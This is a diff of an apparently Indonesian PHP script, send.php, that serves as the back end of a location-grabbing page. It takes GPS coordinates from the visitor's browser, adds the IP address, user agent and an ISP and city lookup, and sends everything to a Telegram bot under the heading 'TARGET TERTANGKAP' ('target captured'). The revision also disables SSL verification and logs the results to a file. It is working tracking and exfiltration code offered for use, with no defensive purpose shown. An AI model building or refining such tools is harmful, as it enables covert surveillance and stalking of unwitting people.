@@ -1,59 +1,62 @@
 <?php
-// send.php
-require_once 'config.php';
-
+// send.php — Versi Perbaikan
 header('Content-Type: application/json');
 header('Access-Control-Allow-Origin: *');
 
-$input = json_decode(file_get_contents('php://input'), true);
+// Ambil konfigurasi
+require_once 'config.php';
 
-if (!$input) {
-    http_response_code(400);
-    echo json_encode(['status' => 'error', 'message' => 'No data']);
-    exit;
+// Tangkap data dari JavaScript
+$json = file_get_contents('php://input');
+$data = json_decode($json, true);
+
+// Jika data kosong, kirim peringatan ke telegram (opsional, untuk debug)
+if (!$data) {
+    $data = ['latitude' => 'Gagal', 'longitude' => 'Gagal', 'accuracy' => '0'];
 }
 
-$lat = $input['latitude'] ?? null;
-$lon = $input['longitude'] ?? null;
-$accuracy = $input['accuracy'] ?? null;
+$lat = $data['latitude'] ?? 'Unknown';
+$lon = $data['longitude'] ?? 'Unknown';
+$acc = $data['accuracy'] ?? 'Unknown';
 $ip = $_SERVER['REMOTE_ADDR'] ?? 'Unknown';
-$userAgent = $_SERVER['HTTP_USER_AGENT'] ?? 'Unknown';
-$timestamp = date('Y-m-d H:i:s');
+$ua = $_SERVER['HTTP_USER_AGENT'] ?? 'Unknown';
+$waktu = date('Y-m-d H:i:s');
 
-// Ambil info ISP via ip-api
-$ispInfo = @file_get_contents("http://ip-api.com/json/{$ip}?fields=status,country,regionName,city,district,zip,isp,org,as,query");
-$ispData = json_decode($ispInfo, true);
+// Ambil Info ISP (Gunakan fungsi yang lebih aman)
+$isp_info = @file_get_contents("http://ip-api.com/json/{$ip}?fields=status,country,regionName,city,isp,org,query");
+$isp = json_decode($isp_info, true);
 
-$mapsLink = ($lat && $lon) ? "https://www.google.com/maps?q={$lat},{$lon}" : 'Tidak tersedia';
+$maps = ($lat !== 'Unknown') ? "https://www.google.com/maps?q={$lat},{$lon}" : "Tidak ada GPS";
 
-$message = "📍 *LOKASI TERTANGKAP*\n\n";
-$message .= "🕐 *Waktu:* {$timestamp}\n";
-$message .= "🌐 *IP:* `{$ip}`\n";
-$message .= "📡 *ISP:* " . ($ispData['isp'] ?? 'Unknown') . "\n";
-$message .= "🏢 *Org:* " . ($ispData['org'] ?? 'Unknown') . "\n";
-$message .= "🌍 *Negara:* " . ($ispData['country'] ?? 'Unknown') . "\n";
-$message .= "🗺️ *Provinsi:* " . ($ispData['regionName'] ?? 'Unknown') . "\n";
-$message .= "🏙️ *Kota/Kab:* " . ($ispData['city'] ?? 'Unknown') . "\n";
-$message .= "📮 *Kode Pos:* " . ($ispData['zip'] ?? 'Unknown') . "\n";
-$message .= "📌 *Koordinat:* {$lat}, {$lon}\n";
-$message .= "🎯 *Akurasi:* {$accuracy} meter\n";
-$message .= "📱 *Device:* " . substr($userAgent, 0, 100) . "\n\n";
-$message .= "🔗 [Buka di Google Maps]({$mapsLink})";
+// Susun Pesan
+$msg = "📍 *TARGET TERTANGKAP*\n\n";
+$msg .= "⏰ Waktu: {$waktu}\n";
+$msg .= "🌐 IP: `{$ip}`\n";
+$msg .= "📡 ISP: " . ($isp['isp'] ?? 'Unknown') . "\n";
+$msg .= "🏙️ Kota: " . ($isp['city'] ?? 'Unknown') . ", " . ($isp['regionName'] ?? 'Unknown') . "\n";
+$msg .= "🎯 GPS: {$lat}, {$lon} (Akurasi: {$acc}m)\n";
+$msg .= "📱 HP: " . substr($ua, 0, 50) . "...\n\n";
+$msg .= "🔗 [Buka Google Maps]({$maps})";
 
+// Kirim ke Telegram via cURL
 $url = "https://api.telegram.org/bot" . BOT_TOKEN . "/sendMessage";
-$postData = [
+$post = [
     'chat_id' => CHAT_ID,
-    'text' => $message,
-    'parse_mode' => 'Markdown',
-    'disable_web_page_preview' => false
+    'text' => $msg,
+    'parse_mode' => 'Markdown'
 ];
 
 $ch = curl_init($url);
 curl_setopt($ch, CURLOPT_POST, 1);
-curl_setopt($ch, CURLOPT_POSTFIELDS, http_build_query($postData));
+curl_setopt($ch, CURLOPT_POSTFIELDS, http_build_query($post));
 curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
-$response = curl_exec($ch);
+curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false); // Bypass SSL jika hosting error
+curl_setopt($ch, CURLOPT_TIMEOUT, 10);
+$res = curl_exec($ch);
 curl_close($ch);
 
-echo json_encode(['status' => 'ok']);
+// Log hasil untuk debug
+file_put_contents('log_akses.txt', "Data diterima. Respon Telegram: " . $res . "\n", FILE_APPEND);
+
+echo json_encode(['status' => 'success']);
 ?>
